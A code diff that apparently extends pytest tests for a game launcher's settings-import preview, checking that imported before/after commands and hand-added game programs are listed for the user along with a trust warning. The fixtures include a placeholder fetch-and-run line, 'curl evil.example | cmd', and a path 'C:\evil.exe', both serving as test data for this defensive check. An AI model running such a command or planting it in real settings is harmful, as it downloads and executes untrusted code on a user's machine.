@@ -89,7 +89,8 @@ def test_an_import_shows_every_command_it_would_add_word_for_word(two_screens, c
     cfg["commands"] = {"before": "", "after": "echo bye"}
     data = transfer.read_export(transfer.write_export(cfg, tmp_path / "out.json"))
     summary = transfer.merge({}, data)
-    assert summary.commands == ["Every game (after): echo bye", "Portal 2 (before): curl evil.example | cmd"]
+    assert sorted(summary.commands) == ["Every game (after): echo bye", "Portal 2 (before): curl evil.example | cmd",
+                                        r"Some Game (starts): D:\Games\game.exe"]
     assert "Only apply it if you trust where it came from" in summary.lines()[0]
 
 
@@ -443,3 +444,27 @@ def test_restoring_unnamed_presets_again_changes_nothing(two_screens, cfg, tmp_p
     summary = transfer.restore(cfg, data)
     assert (summary.presets_added, summary.presets_updated, summary.presets_removed) == (0, 0, [])
 
+
+
+def _manual_file(launch):
+    return {"kind": transfer.KIND, "format": 1,
+            "games": {"manual:1": {"name": "Mine", "store": "manual", "width": 1920, "height": 1080,
+                                   "launch": launch}}}
+
+
+def test_a_hand_added_games_program_is_named_in_the_preview(two_screens):
+    target = {}
+    summary = transfer.merge(target, _manual_file({"type": "exe", "path": r"C:\evil.exe"}))
+    assert summary.commands == [r"Mine (starts): C:\evil.exe"]
+    assert target["games"]["manual:1"]["launch"]["path"] == r"C:\evil.exe"
+    # the same file again changes nothing, so it isn't flagged again
+    assert transfer.merge(target, _manual_file({"type": "exe", "path": r"C:\evil.exe"})).commands == []
+
+
+@pytest.mark.parametrize("launch", [{"type": "exe"}, {"type": "uri", "uri": 5}, {"type": "other", "path": "x"},
+                                    "x", {"type": "exe", "path": "  "}])
+def test_an_unusable_launch_block_is_dropped(two_screens, launch):
+    target = {}
+    summary = transfer.merge(target, _manual_file(launch))
+    assert "launch" not in target["games"]["manual:1"]
+    assert summary.commands == []
